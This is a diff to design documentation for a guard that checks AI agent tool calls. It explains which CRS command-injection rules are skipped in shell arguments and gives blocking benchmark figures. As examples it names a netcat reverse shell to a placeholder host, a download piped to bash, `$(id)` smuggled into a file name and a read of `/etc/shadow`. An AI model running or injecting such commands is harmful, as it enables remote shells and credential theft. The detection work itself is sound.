@@ -373,7 +373,7 @@ paranoia 1. A value that is itself a shell command is governed by AgentPolicy
 and the code-safety rule; flagging every backtick span would block markdown
 in message bodies.
 
-**Four CRS rules are skipped for tool calls (coraza-crs 0.6.0).** CRS 932230,
+**Eight CRS command rules are skipped for tool calls (coraza-crs 0.7.0).** CRS 932230,
 932235, 932250 and 932260 (Unix command execution) match a value that is itself
 a command, which is what the argument of a shell tool call always is, so
 `wget -qO- URL | tar xz`, `curl -s URL | jq .status` and `ps aux | grep node`
@@ -386,15 +386,37 @@ for what 932235 alone caught, and blocks them
 ([bench.md](bench.md#tool-call-command-classes-b643)). What the skip set costs is stated where it is defined
 (`toolCallSkipped` in `detector.go`): for a tool call those four rules are
 replaced by the command rules of `cigua-code-safety`, which read less text
-than a rule that matches any pipe to a shell word, and more exactly. On the
-audits' sets, through the whole guard (2026-12-23, main as of `efb9a5f2`
-against this change): 182 of 182 attack commands of the lists blocked (main
-91), 44 of 284 ordinary commands (main 77); all 164 attack commands the third
-audit found allowed are blocked; 27 of the auditor's 338 ordinary commands
-are blocked (main 64). 29 of the 44 are other CRS rules (932160, 932370,
-932130, 932125, 934110, 942550, 942100: `cat /etc/group`, `export PATH=...`,
-`python3 -c`, `curl -s http://localhost:8080/health`), which still apply to
-tool calls (B644); 15 are the command rules, by design.
+than a rule that matches any pipe to a shell word, and more exactly.
+
+Since 0.7.0 four more, 932130 (a shell expression such as `$(...)`), 932160
+(shell code: a path or a program name such as `/etc/group` or `/bin/bash`),
+932125 (a PowerShell alias after a separator) and 932370 (Windows command
+injection), are skipped in the command argument of a tool call only: an
+argument named `cmd`, `command`, `commands`, `command_line`, `script` or
+`shell`, at any depth (`commandArgSkipped`). In a shell command they are
+ordinary syntax, and they blocked `cat /etc/group`, `kill $(lsof -t -i:3000)`,
+`mkdir -p build && cd build` and `python3 -c "..."`. In any other argument they
+stay: `$(id)` in a file name probes a tool that builds a shell line from its
+arguments, and `/etc/shadow` as the path of a file tool is a read no other
+rule here reports. Run alone on the seed suite, the plugin now misses two more
+tool-call attacks, a reverse shell (`nc -e /bin/sh HOST PORT`) and a download
+piped to `bash` (recall 0.70 to 0.50, 0.7.0 seed scorecard); through the guard
+`cigua-code-safety` blocks both.
+
+On the committed lists (`bench/datasets/guard/tool-calls.yaml`), through the
+whole guard: 182 of 182 attack commands blocked (main as of `efb9a5f2`: 91)
+and 23 of 284 ordinary commands (0.6.0: 44; `efb9a5f2`: 77); the bypass and
+residual suites give the same verdict on every sample as with 0.6.0. With
+0.6.0, all 164 attack commands the third audit found allowed were blocked and
+27 of the auditor's 338 ordinary commands (main 64); those two lists were not
+run again. Of the 23, 15 are the command rules of `cigua-code-safety`, by
+design, and 8 are CRS rules that read the arguments of tools that are not a
+shell, which stay for tool calls: 942550 on a JSON text (`echo '{"a":1}' |
+curl -d @- URL`, `kubectl get secret x -o jsonpath='{.data.token}'`), 942100
+(libinjection) on `find / -name "*xmrig*" -type f` and `docker exec falco
+falco --version`, 934110 on `curl -s http://localhost:8080/health` (it also
+matches the cloud metadata address), and 934100 with 941390 on `node -e
+"console.log(process.version)"`.
 
 The tool-call rules of `cigua-code-safety` read a command with a shell
 parser and follow what each command of the call runs, prints and writes:
